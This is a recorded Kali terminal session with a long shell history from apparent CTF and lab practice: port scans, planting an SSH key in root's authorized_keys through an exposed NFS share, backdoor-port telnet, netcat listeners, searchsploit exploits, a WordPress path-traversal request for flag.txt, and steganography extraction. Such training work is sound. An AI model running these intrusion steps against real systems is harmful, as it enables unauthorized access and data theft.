@@ -1,0 +1,2004 @@
+Script started on 2026-12-08 18:37:50-05:00 [TERM="xterm-256color" TTY="/dev/pts/2" COLUMNS="81" LINES="40"]
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004hlllsls[?1l>[?2004l
+images  index.qmd  raw_session.log
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004hnnnewroom test-room sample-check "Test Room: Pipeline Check"
+na                                                        nammpm na n newroom test-room sample-check "Test Room: Pipeline Check"nm                                                        nmap -sC -sV -p 0-65535 [REDACTED_IP]nmC                                   nmCnm nmap -sC -sV -p 0-65535 [REDACTED_IP]nmanmaapnmap -sC -sC-sV -sV-p -p0-65535 [REDACTED_IP] [?1l>[?2004lStarting Nmap 7.991 ( https://nmap.org ) at 2026-12-08 18:54 -0500
+Nmap scan report for [REDACTED_IP]
+Host is up (0.054s latency).
+Not shown: 65534 closed tcp ports (reset)
+PORT      STATE SERVICE VERSION
+22/tcp    open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.5 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 f9:c5:2b:70:7c:02:ad:0e:9a:89:4a:b6:67:ee:28:61 (ECDSA)
+|_  256 b3:d3:25:22:9f:f0:68:11:c0:13:06:f4:be:25:6b:1c (ED25519)
+31337/tcp open  http    Werkzeug httpd 3.1.9 (Python 3.12.3)
+|_http-server-header: Werkzeug/3.1.9 Python/3.12.3
+|_http-title: Cypher Creek Ransom Portal
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 35.84 seconds
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004h[?2004l
+
+Script done on 2026-12-08 19:06:02-05:00 [COMMAND_EXIT_CODE="0"]
+Script started on 2026-12-13 22:05:04-05:00 [TERM="xterm-256color" TTY="/dev/pts/3" COLUMNS="81" LINES="40"]
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004hhhhistoryhihissttoorryhistory[?1l>[?2004l
+    1  uname -a
+    2  VBoxClient-all
+    3  sudo systemctl enable virtualbox-guest-utils
+    4  sudo systemctl start virtualbox-guest-utils
+    5  sudo reboot 
+    6  shutdown -n
+    7  shutdown -f
+    8  shutdown --now
+    9  shutdown now
+   10  nc -l locallhost -p 8080
+   11  nc -l 127.0.0.1 -p 8080
+   12  nc -l 127.0.0.1:8080
+   13  nc --help
+   14  nc -h
+   15  clear
+   16  nc
+   17  nc -l
+   18  nc -l localhost
+   19  nc -l localhost -p 12345
+   20  nc 127.0.0.1 -p 8080
+   21  nc 127.0.0.1:8080
+   22  nc 127.0.0.1
+   23  nc localhost
+   24  nc localhost -p 12345
+   25  ifconfig
+   26  nc -l localhost -p 12345
+   27  nc -l -p 12345
+   28  nc -h
+   29  nc -u -l 12345
+   30  nc -u -l -p 12345
+   31  nc google.com
+   32  nc google.com 80
+   33  sudo systemctl enable virtualbox-guest-utils
+   34  sudo systemctl start virtualbox-guest-utils
+   35  nmap -sS -sV okademyusa.com -p1-1024
+   36  nmap -sS -sV [REDACTED_IP]-254 -p1-1024
+   37  nmap -sS -sV [REDACTED_IP] -p1-1024
+   38  nmap -sS -sV [REDACTED_IP]-254 -p1-1024
+   39  nslookup 75.75.75.75
+   40  nmap -sS -sV [REDACTED_IP]-254 -p80 -p443
+   41  nmap -sS -sV [REDACTED_IP]-254 -p80,443
+   42  a2enmod proxy_fxgi setenvif
+   43  a2enconf php8.4-fpm
+   44  sudo a2enconf php8.4-fpm
+   45  systemctl reload apache2
+   46  systemctl enable apache2
+   47  systemctl start  apache2
+   48  systemctl reload apache2
+   49  systemctl stop  apache2
+   50  dvwa start
+   51  dvwa-start -h
+   52  find / -name php.ini
+   53  vim /usr/share/dvwa/php.ini
+   54  ls -l  /usr/share/dvwa/php.ini
+   55  man chmod
+   56  chmod a+w  /usr/share/dvwa/php.ini
+   57  sudo chmod a+w  /usr/share/dvwa/php.ini
+   58  ls -l  /usr/share/dvwa/php.ini
+   59  vim /usr/share/dvwa/php.ini
+   60  systemctl reload apache2
+   61  systemctl enable apache2
+   62  systemctl start apache2
+   63  whereis dvwa
+   64  cd /etc/dwva
+   65  cd /etc/dvwa
+   66  ls
+   67  cd config
+   68  ls
+   69  less config.inc.php
+   70  less config.inc.php.dist
+   71  vim  config.inc.php
+   72  sudo vim  config.inc.php
+   73  cd /etc/php
+   74  ls
+   75  cd 8.4
+   76  ls
+   77  cd fpm
+   78  ls
+   79  sudo vim php.ini
+   80  systemctl reload apache2
+   81  dvwa-stop
+   82  dvwa-start
+   83  ls
+   84  sudo vim php.ini
+   85  ls /etc/dvwa/config
+   86  ls /etc/dvwa/config/
+   87  ls -l /etc/dvwa/config/
+   88  sudo apt install dvwa
+   89  sudo apt autoremove
+   90  nc 
+   91  ping -c 4 google.com
+   92  ip addr
+   93  ping -c 4 192.168.56.1
+   94  sudo apt install -y virtualbox-guest-x11
+   95  sudo reboot
+   96  syslog
+   97  ls
+   98  sudo ./VBoxDarwinAdditionsUninstall.tool
+   99  sudo systemctl stop vboxadd-service
+  100  sudo systemctl disable vboxadd-service
+  101  sudo rm -rf /opt/VBoxGuestAdditions-7.0.12
+  102  sudo rm -f /etc/init.d/vboxadd
+  103  sudo rm -f /etc/init.d/vboxadd-service
+  104  sudo apt update
+  105  sudo apt list --upgradable
+  106  sudo apt install -y virtualbox-guest-x11 virtualbox-guest-utils
+  107  sudo systemctll enable virtualbox-guest-utils
+  108  sudo systemctl enable virtualbox-guest-utils
+  109  sudo apt update && sudo apt dist-upgrade -y
+  110  sudo apt install --resinstall -y virtualbox-guest-x11 virtualbox-guest-utils
+  111  apt install --help
+  112  sudo apt --resinstall -y install virtualbox-guest-x11 virtualbox-guest-utils
+  113  sudo apt --reinstall -y install virtualbox-guest-x11 virtualbox-guest-utils
+  114  sudo apt autoremove
+  115  sudo reboot
+  116  cat /var/log/vboxadd-install.log
+  117  sudo cat /var/log/vboxadd-install.log
+  118  sudo dmesg | grep vbox
+  119  lsmod | grep vbox
+  120  systemctl status vboxadd-service
+  121  systemctl status vboxadd-service | less
+  122  sudo cat /var/log/vboxadd-install.log
+  123  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd uninstall
+  124  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd cleanup
+  125  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd status
+  126  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd status-kernel
+  127  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd stop
+  128  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd reload
+  129  sudo /opt/VBoxGuestAdditions-7.0.12/init/vboxadd start
+  130  systemctl status vboxadd-service | less
+  131  systemctl daemon-reload
+  132  systemctl status vboxadd-service | less
+  133  systemctl status vboxadd-service
+  134  systemctl status vboxadd-service | less
+  135  systemctl reload vboxadd-service
+  136  systemctl start vboxadd-service
+  137  systemctl daemon-reload
+  138  journalctl -xeu vboxadd-service
+  139  systemctl status vboxadd-service | less
+  140  sudo rm -f /etc/systemd/system/vboxadd-service.service
+  141  sudo systemctl daemon-reload
+  142  sudo systemctl enable --now virtualbox-guest-utils
+  143  systemctl status vboxadd-guest-utils
+  144  systemctl status vboxadd-service | less
+  145  ls
+  146  ls ./vm_shared/
+  147  ping -c 4 google.com
+  148  ns
+  149  nslookup 75.75.75.75
+  150  wget google.com
+  151  ping -c 4 google.com
+  152  ip addr
+  153  ping -c 4 192.168.56.3
+  154  ping -c 4 192.168.56.1
+  155  nc 192.168.56.3
+  156  nc 192.168.56.3 -p 80
+  157  nc 192.168.56.3 -p 8080
+  158  nc 192.168.56.3 80
+  159  nc --help
+  160  nc -h
+  161  nc 192.168.56.3 8080
+  162  nc -k 192.168.56.3 8080
+  163  nmap -sS -sV 192.168.56.3
+  164  lynx
+  165  lynx -h
+  166  wget http://192.168.56.3
+  167  ls
+  168  cat index.html
+  169  ls
+  170  cat index.html.1
+  171  nmap -sC -sV 192.168.56.3
+  172  nmap -sC -sV 192.168.56.3 > nmap_scan_script_results.txt
+  173  ls
+  174  cp nmap_scan_script_results.txt vm_shared
+  175  login msfadmin@192.168.56.3
+  176  ls
+  177  ip addr
+  178  nmap --help | less
+  179  ping -c 4 192.168.56.3
+  180  nmap -sn 192.168.56.3 -oG week04_ping_sweep
+  181  nmap -sn 192.168.56.0/24 -oG week04_ping_sweep
+  182  nmap -sn -n 192.168.56.0/24 -oG week04_ping_sweep
+  183  ls
+  184  cat week04_ping_sweep
+  185  clear
+  186  nmap -sV -O -n 192.168.56.3
+  187  nmap -sV -O -n 192.168.56.3 -oG week4_ports_services_versions
+  188  ls
+  189  telnet 192.168.56.3
+  190  less week4_ports_services_versions
+  191  less week4_ports_services_versions | grep 80/tcp
+  192  cat week4_ports_services_versions | grep 80/tcp
+  193  cat week4_ports_services_versions | less
+  194  cat week4_ports_services_versions | grep 80/open
+  195  clear
+  196  nmap -A -T4 192.168.56.3 -oG -oN week04_aggresive_scan
+  197  nmap -A -T4 192.168.56.3 -oGN week04_aggresive_scan
+  198  nmap -h | less
+  199  nmap -A -T4 192.168.56.3 -oA week04_aggresive_scan
+  200  nmap -A -T4 -n 192.168.56.3 -oA week04_aggresive_scan
+  201  ip addr
+  202  ftp 192.168.56.3
+  203  ls
+  204  cat week04_aggresive_scan.nmap
+  205  ping google.com
+  206  sudo apt update && sudo apt upgrade nmap -y
+  207  sudo apt autoremove
+  208  apt ?
+  209  apt --help
+  210  apt show nmap
+  211  apt depends nmap
+  212  apt rdepends nmap
+  213  dpkg -s nmap
+  214  dpkg -l
+  215  nmap
+  216  nmap -sn 192.168.56.3
+  217  rlogin -l 192.168.56.4
+  218  rlogin -l msfadmin 192.168.56.4
+  219  rlogin -l root 192.168.56.4
+  220  rlogin -l root 192.168.56.3
+  221  rsh
+  222  rsh-client
+  223  apropos rsh-client
+  224  rsh -l root 192.168.56.4
+  225  rsh -l root 192.168.56.3
+  226  nmap -p0-65535 192.168.56.3
+  227  nmap -p0-65535 -n 192.168.56.3
+  228  nmap -p0-65535 -n -T4 192.168.56.3
+  229  nmap -p0-1024 -n -T4 192.168.56.3
+  230  rlogin -l root 192.168.56.3
+  231  rlogin
+  232  rlogin -l msfadmin@192.168.56.3
+  233  rlogin -l root root@192.168.56.3
+  234  rlogin -l msfadmin msfadmin@192.168.56.3
+  235  rlogin -8 -l root  192.168.56.3
+  236  rsh -l root 192.168.56.3 /bin/bash
+  237  ssh msfadmin@192.168.56.3
+  238  ls
+  239  cat week04_ping_sweep | less
+  240  cat week4_ports_services_versions| less
+  241  sudo apt update && sudo apt install netkit-rsh-client
+  242  telnet 192.168.56.3
+  243  telnet -h
+  244  telnet --usage
+  245  telnet -l root 192.168.56.3
+  246  telnet 192.168.56.3
+  247  ping 192.168.5565.3
+  248  ping 192.168.56.3
+  249  rlogin -l root 192.168.56.3
+  250  msfconsole
+  251  ls ~/.msf4
+  252  ls ~/.msf4/modules
+  253  ls /usr/share/metasploit-framework/modules/
+  254  cat /usr/share/metasploit-framework/modules/README.md
+  255  ping 192.168.56.3
+  256  nmap -p0-65535 -n -T4 192.168.56.3
+  257  nmap -p0-1024 -n -T4 192.168.56.3
+  258  ip addr
+  259  nmap -p0-65535 -n -T4 192.168.56.3
+  260  rlogin -l root 192.168.56.3
+  261  rpcinfo -p 192.168.56.3
+  262  showmount -e 192.168.56.3
+  263  showmount -h
+  264  showmount --all 192.168.56.3
+  265  man showmount
+  266  ssh-keygen 
+  267  ssh-keygen --rsa
+  268  ssh-keygen -t rsa
+  269  mkdir /tmp/r00t
+  270  man mount
+  271  mount -t nfs 192.168.56.3:/ /tmp/r00t/
+  272  cat ~/.ssh/id_rsa >> /tmp/r00t/root/.ssh/authorized_keys
+  273  man mount
+  274  sudo mount -t nfs 192.168.56.3:/ /tmp/r00t/
+  275  mount
+  276  mount | grep 192.168.56.3
+  277  cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  278  sudo cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  279  ls /tmp/r00t/root
+  280  ls -l/tmp/r00t/root
+  281  ls -l /tmp/r00t/root
+  282  ls -l /tmp/r00t/
+  283  sudo chmod a+w /tmp/r00t/root
+  284  ls -l /tmp/r00t/
+  285  sudo cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  286  man chmod
+  287  sudo chmod -R a+w /tmp/r00t/root
+  288  sudo cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  289  umount /tmp/r00t 
+  290  sudo umount /tmp/r00t 
+  291  ssh root@192.168.56.3
+  292  man ssh
+  293  ssh -c rsa root@192.168.56.3
+  294  man ssh
+  295  ssh -i ~/.ssh/id_rsa root@192.168.56.3
+  296  man ssh
+  297  ssh -i ~/.ssh/id_rsa -Z -v  root@192.168.56.3
+  298  ls ./.ssh
+  299  ssh -i ~/.ssh/ -Z -v  root@192.168.56.3
+  300  ssh -i ~/.ssh/id_rsa_pub -Z -v  root@192.168.56.3
+  301  who
+  302  ssh -i ~/.ssh/id_rsa_pub  root@192.168.56.3
+  303  ssh -i ~/.ssh/id_rsa.pub  root@192.168.56.3
+  304  ssh -i ~/.ssh/id_rsa.pub  -v root@192.168.56.3
+  305  man ssh
+  306  man 8 ssd
+  307  man 8 sshd
+  308  man ssh-keygen
+  309  ssh -i ~/.ssh/id_rsa  -v -o HostKeyAlogrithms=+ssh_rsa root@192.168.56.3
+  310  ssh -i ~/.ssh/id_rsa  -v -o HostKeyAlogrithms=+ssh-rsa root@192.168.56.3
+  311  ssh -G dummyhost
+  312  ssh -G dummyhost | grep rsa
+  313  sudo sshd -t
+  314  ssh -i ~/.ssh/id_rsa  -v -o HostKeyAlgorithms=+ssh-rsa root@192.168.56.3
+  315  ssh  -v -o HostKeyAlgorithms=+ssh-rsa root@192.168.56.3
+  316  ssh  -v -o HostKeyAlgorithms=+ssh-rsa msfadmin@192.168.56.3
+  317  who
+  318  whoami
+  319  users
+  320  groups
+  321  cat ~/.ssh/ssh_config
+  322  ls ./.ssh
+  323  ls /etc/ssh/
+  324  cat /etc/ssh/ssh_config
+  325  cp /etc/ssh/ssh_config ~/.ssh/config
+  326  ls ./.ssh
+  327  vim ./.ssh/config
+  328  ssh -v  msfadmin@192.168.56.3
+  329  man 
+  330  man ssh-keygen
+  331  ssh-keygen -f 192.168.56.3
+  332  man ssh-keygen
+  333  ssh-keygen -F 192.168.56.3
+  334  cat ~/.ssh/known_hosts
+  335  cat ~/.ssh/known_hosts
+  336  ssh-keygen -lv -f ~/.ssh/known_hosts
+  337  ls -l ~/.ssh/id_rsa
+  338  whoami
+  339  exir
+  340  exit
+  341  ls
+  342  uname -a
+  343  exit
+  344  msfconsole
+  345  ip addr
+  346  ip addr --help
+  347  ip addr help
+  348  ping 192.168.56.3
+  349  ping google.com
+  350  telnet 192.168.56.3
+  351  telnet 192.168.56.3 6200
+  352  telnet 192.168.56.3 21
+  353  telnet 192.168.56.3 6200
+  354  whoami
+  355  uname -a
+  356  telnet 192.168.56.3 6200
+  357  telnet 192.168.56.3 21
+  358  telnet 192.168.56.3 6200
+  359  telnet 192.168.56.3 1524
+  360  telnet 192.168.56.3 1525
+  361  telnet 192.168.56.3 1523
+  362  telnet 192.168.56.3 1524
+  363  ls
+  364  cat nine_exploits_distcc
+  365  mv nine_exploits_distcc nine_exploits_distcc.rc
+  366  vim nine_exploits_distcc.rc
+  367  sudo ss -lptn 'sport = :4444'
+  368  sudo kill -9 40583
+  369  vim nine_exploits_distcc.rc
+  370  smbclient -L //192.168.56.3
+  371  msfconsole
+  372  smbclient  //192.168.56.3/tmp
+  373  sudo ss -lptn 'sport = :4444'
+  374  man ss
+  375  sudo ss -lptn 'sport = :4444'
+  376  ps aux
+  377  ps aux | grep msfconsole
+  378  sudo ss
+  379  sudo ss -l
+  380  man ss
+  381  man ip
+  382  l;s
+  383  wget https://challenge-files.cylabacademy.net/library/bf6ce90b17a773e3381a0b32b3bc624a0c8818e09346f5cee59e9fc66088934a/network-dump.flag.pcap
+  384  ping google.com
+  385  ip addr
+  386  ip eth0 down
+  387  ip help
+  388  ifconfig eth1 up
+  389  ifconfig help
+  390  ifconfig -h
+  391  sudo ifconfig eth1 up
+  392  ping google.com
+  393  wget https://challenge-files.cylabacademy.net/library/bf6ce90b17a773e3381a0b32b3bc624a0c8818e09346f5cee59e9fc66088934a/network-dump.flag.pcap
+  394  file network-dump.flag.pcap
+  395  open wireshark
+  396  ^[[200~'s'9EpP@@
+  397  python
+  398  la
+  399  wget https://challenge-files.cylabacademy.net/library/883849551666a765cd24608e055e165493c49b8e0e07289c311a5fe231a63f36/shark1.pcapng
+  400  file shark1.pcapng
+  401  wget https://challenge-files.cylabacademy.net/library/c867f9c01ef11f33b38ca48b413b5b9b3067891682c49225c0cc97c32bcb4082/tftp.pcapng
+  402  file tftp.pcapng
+  403  exiftool tftp.pcapng
+  404  strings tftp.pcapng
+  405  strings tftp.pcapng -n 7 | grep academy
+  406  cd picoCFT
+  407  ls
+  408  file plan
+  409  cat plan
+  410  file picture1.bmp
+  411  file picture2.bmp
+  412  file picture3.bmp
+  413  file program.deb
+  414  strings -n 7 program.deb
+  415  ./program.deb
+  416  sudo ./program.deb
+  417  cat program.deb
+  418  binwalk program.deb
+  419  binwalk -Me program.deb
+  420  cd /home/kali/picoCFT/_program.deb.extracted/_5A2.extracted/usr/share/doc/steghide/
+  421  ls
+  422  gzip -u README.gz
+  423  gzip --help
+  424  gzip -d README.gz
+  425  ls
+  426  cat README | less
+  427  cat TODO
+  428  steghide
+  429  cd -
+  430  ls
+  431  exiftool picture*.bmp
+  432  apropos steg
+  433  apropos steg*
+  434  strings -n 7 picture1.bmp | grep academy
+  435  strings -n 7 picture2.bmp | grep academy
+  436  strings -n 7 picture3.bmp | grep academy
+  437  strings -n 7 picture3.bmp
+  438  zsteg 
+  439  steghide 
+  440  apt install zsteg
+  441  sudo apt install zsteg
+  442  apt search zsteg
+  443  sudo apt update
+  444  sudo apt install zsteg
+  445  sudo apt search zsteg
+  446  steghide --help
+  447  steghide extract -sf picture1.bmp
+  448  cat plan
+  449  ls
+  450  cd -
+  451  ls
+  452  ls -r
+  453  ls -F
+  454  ls -R
+  455  file BUGS
+  456  cat BUGS
+  457  file copyright
+  458  cat copyright
+  459  cat CREDITS
+  460  cat HISTORY
+  461  steghide --help
+  462  ls
+  463  cat README
+  464  binwalk --help
+  465  cd -
+  466  ls
+  467  binwalk -Mek -C binwalk_extraction -f binwalk_output.txt
+  468  ls
+  469  cat binwalk_output.txt
+  470  ls -l
+  471  rm -rf binwalk_extraction
+  472  binwalk -Mek -C binwalk_extraction -f binwalk_output.txt > output.txt
+  473  cat output.txt
+  474  rm -rf binwalk_extraction
+  475  binwalk -Mek -C binwalk_extraction
+  476  binwalk -Mek -C binwalk_extraction -f binwalk_output.txt program.deb
+  477  cat binwalk_output.txt
+  478  cd /home/kali/picoCFT/binwalk_extraction/_program.deb.extracted/_84.extracted
+  479  ls
+  480  file control
+  481  cat control
+  482  cat md5sums
+  483  cd -
+  484  cat binwalk_output.txt
+  485  ls /home/kali/picoCFT/binwalk_extraction/_program.deb.extracted/_5A2.extracted/usr/share/doc/steghide/_LEAME.gz.extracted
+  486  cd /home/kali/picoCFT/binwalk_extraction/_program.deb.extracted/_5A2.extracted/usr/share/doc/steghide/_LEAME.gz.extracted
+  487  file 0
+  488  cat 0
+  489  cd -
+  490  ls
+  491  cat plan
+  492  cat picture1.bmp
+  493  ls
+  494  reset
+  495  ls
+  496  cd ..
+  497  ls
+  498  ls vm_shared
+  499  cp ~/picoCTF/picture*.bmp ~/vm_shared
+  500  cp ~/picoCFT/picture*.bmp ~/vm_shared
+  501  cd pic
+  502  cd picoCFT
+  503  strings -n 7 picture1.bmp | grep password | passphrase
+  504  strings -n 7 picture1.bmp | grep "password|passphrase"
+  505  strings -n 7 picture1.bmp | grep passphrase
+  506  strings -n 8 picture1.bmp
+  507  strings -n 8 picture1.bmp | grep -e passphrase
+  508  strings -n 8 picture1.bmp | grep -e password
+  509  strings -n 8 picture1.bmp | grep pass
+  510  gem
+  511  gem help commands
+  512  gem search zsteg
+  513  sudo gem install zsteg
+  514  zsteg --version
+  515  zsteg
+  516  zsteg -a picture1.bmp
+  517  zsteg -a picture2.bmp
+  518  zsteg -a picture3.bmp
+  519  zsteg --help
+  520  zsteg -a --extract 'b7p,b,lsb,Yx,prime' picture3.bmp
+  521  zsteg -a --extract 'b7p,b,lsb,Yx,prime' picture3.bmp > my_exec_file
+  522  file my_exec_file
+  523  sh ./my_exec_file
+  524  xxd --help
+  525  xxd my_exec_file
+  526  unzip picture1.bmp
+  527  unzip picture2.bmp
+  528  steghide --help
+  529  steghide extract -sf picture1.bmp -p password
+  530  steghide extract -sf picture1.bmp -p diligence
+  531  steghide extract -sf picture1.bmp -p ""
+  532  steghide extract -sf picture1.bmp -p passphrase
+  533  steghide extract -sf picture1.bmp -p tftprocks
+  534  steghide extract -sf picture1.bmp -p tftprocks!
+  535  steghide extract -sf picture1.bmp -p academy
+  536  steghide extract -sf picture1.bmp -p steghide
+  537  la
+  538  cd picoCFT
+  539  ls
+  540  steghide extract -sf picture1.bmp -p DUEDILIGENCE
+  541  steghide extract -sf picture1.bmp -p duediligence
+  542  steghide extract -sf picture1.bmp -p DUEDILIGENCE
+  543  steghide extract -sf picture2.bmp -p DUEDILIGENCE
+  544  steghide extract -sf picture3.bmp -p DUEDILIGENCE
+  545  ls
+  546  cat flag.txt
+  547  ping [REDACTED_IP]
+  548  nmap -sC -sV -p 8080 [REDACTED_IP]
+  549  nmap -sC -sV -p- [REDACTED_IP]
+  550  smbclient  -N -L //[REDACTED_IP]
+  551  smbclient  -N -L //[REDACTED_IP]/users
+  552  smbclient  -N -L -U bob //[REDACTED_IP]/users
+  553  smbclient  -U bob //[REDACTED_IP]/users
+  554  ls
+  555  cat flag.txt
+  556  whatweb
+  557  eyewitness
+  558  whatweb -l
+  559  whatweb -l | less
+  560  whatweb --info-plugins Zoom
+  561  clear
+  562  ffuf
+  563  apropos SecWord
+  564  ls /usr/share/bin/
+  565  ls /usr/share/bin
+  566  ls /usr/bin/
+  567  ls /usr/share/
+  568  ls /usr/share/ | grep SecList
+  569  ls /usr/share/ | grep -i SecList
+  570  ls /usr/share/ | grep -i Sec
+  571  ls /usr/share/
+  572  clear
+  573  sudo apt -y install seclists
+  574  apropos SecLists
+  575  ls /usr/share/
+  576  whereis seclists
+  577  ls /usr/bin
+  578  ls /usr/bin/seclists/
+  579  ls /usr/bin/seclists
+  580  file /usr/bin/seclists
+  581  ls /usr/share/seclists
+  582  cat /etc/resolve.conf
+  583  touch /etc/resolve.conf
+  584  sudo touch /etc/resolve.conf
+  585  vim  /etc/resolve.conf
+  586  sudo vim  /etc/resolve.conf
+  587  ping 154.57.164.83
+  588  nmap -sC -sV -p32600 154.57.164.83
+  589  gobuster dir -u 154.57.164.83 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  590  gobuster dir -u http://154.57.164.83:32600 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  591  gobuster dns -u http://154.57.164.83:32600 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  592  gobuster dns -d http://154.57.164.83:32600 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  593  curl -IL 154.57.164.83:32600
+  594  whatweb 154.57.164.83:32600
+  595  openvpn academy-regular.ovpn
+  596  ping google.com
+  597  sudo openvpn academy-regular.ovpn
+  598  exit
+  599  ssh bandit0@bandit.labs.overthewire.org:2220
+  600  ssh --help
+  601  ssh bandit0@bandit.labs.overthewire.org -p 2220
+  602  ssh bandit1@bandit.labs.overthewire.org -p 2220
+  603  ssh bandit2@bandit.labs.overthewire.org -p 2220
+  604  ssh bandit3@bandit.labs.overthewire.org -p 2220
+  605  ssh bandit4@bandit.labs.overthewire.org -p 2220
+  606  shutdown now
+  607  ssh bandit0@bandit.labs.overthewire.org:2220
+  608  ssh --help
+  609  ssh bandit0@bandit.labs.overthewire.org -p 2220
+  610  ssh bandit1@bandit.labs.overthewire.org -p 2220
+  611  ssh bandit2@bandit.labs.overthewire.org -p 2220
+  612  ssh bandit3@bandit.labs.overthewire.org -p 2220
+  613  ssh bandit4@bandit.labs.overthewire.org -p 2220
+  614  shutdown now
+  615  msfconsole
+  616  nmap -sC -sV -p 40436  154.57.164.67
+  617  searchsploit apache httpd 2.4.41
+  618  searchsploit apache
+  619  searchsploit apache httpd
+  620  searchsploit --help
+  621  searchsploit -x 50383
+  622  ls
+  623  mkdir htb
+  624  cd htb
+  625  mkdir intro; cd intro
+  626  searchsploit -m 50383
+  627  ls -l 50383.sh
+  628  vim 50383.sh
+  629  bash ./50383.sh
+  630  gobuster  -n http://154.57.164.67:40436 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  631  gobuster  dir http://154.57.164.67:40436 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  632  gobuster  dir -url http://154.57.164.67:40436 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  633  wget http://154.57.164.67:40436/index.php
+  634  cat index.php
+  635  ip addr
+  636  nmap -sC -sV 154.57.164.67
+  637  searchsploit apache httpd
+  638  searchsploit apache 2.4.41
+  639  searchsploit wordpress
+  640  searchsploit apache mod_rewrite
+  641  searchsploit -x multiple/webapps/47689.md
+  642  searchsploit wordpress 5.6.1
+  643  searchsploit simple backup
+  644  searchsploit -x php/webapps/51937.txt
+  645  searchsploit -m php/webapps/51937.txt
+  646  ls
+  647  file 51937.txt
+  648  python 51937.txt
+  649  python 51937.txt 154.57.164.66:38600 flag.txt 5
+  650  python 51937.txt http://154.57.164.66:38600/wp-admin flag.txt 5
+  651  cat simplebackup_flag.txt
+  652  curl -vi https://http://154.57.164.66:38600/wp-admin/tools.php
+  653  curl -vi https://154.57.164.66:38600/wp-admin/tools.php
+  654  curl -vi http://154.57.164.66:38600/wp-admin/tools.php
+  655  ls
+  656  wget http://154.57.164.66:38600/flag.txt
+  657  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt
+  658  wget  http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt
+  659  ls
+  660  cat wget-log
+  661  cat 'tools.php?page=backup_manager'
+  662  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../flag.txt
+  663  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../flag.txt
+  664  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../../flag.txt
+  665  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../../../flag.txt
+  666  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=flag.txt
+  667  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt
+  668  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt'
+  669  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../flag.txt'
+  670  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../flag.txt'
+  671  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../../flag.txt'
+  672  clear
+  673  ssh user1@154.57.164.69:34137 -p password1
+  674  ssh user1@154.57.164.69 -p 34137
+  675  ssh user1@154.57.164.72 -p 33457
+  676  ssh root@154.57.164.72 -p 33457
+  677  ssh user2@154.57.164.72 -p 33457
+  678  ssh user1@154.57.164.72 -p 33457
+  679  ssh user1@154.57.164.71 -p 36260
+  680  unix-privesc-check --help
+  681  unix-privesc-check standard
+  682  msfconsole
+  683  sudo apt update && sudo apt install metasploit-framework
+  684  msfconsole
+  685  nc -lvnp 9443
+  686  jobs
+  687  fg
+  688  nc -lvnp 9443
+  689  ps aux | grep nc
+  690  jobs
+  691  nc -lvnp 9443
+  692  nc
+  693  nc [REDACTED_IP]
+  694  nc [REDACTED_IP] 80
+  695  nc -lvnp 9443
+  696  ./linpeas.sh
+  697  ./linpeas.sh --help
+  698  ./linpeas.sh -i 154.57.164.69 -p 34137
+  699  nmap -sC -sV -p 34137  154.57.164.69
+  700  ./linpeas.sh -i 154.57.164.69 -p 34137 -a
+  701  ./linpeas.sh -i 154.57.164.69 -p 34137 -taq
+  702  ./linpeas.sh -taq
+  703  clear
+  704  cd ~/htb
+  705  ls
+  706  cd intro
+  707  ssh-keygen -h
+  708  ssh-keygen --help
+  709  ssh-keygen -f ./key
+  710  ls
+  711  cat key.pub
+  712  vim id_rsa
+  713  cat id_rsa
+  714  wc id_rsa
+  715  ssh -i id_rsa root@154.57.164.71 -p 36260
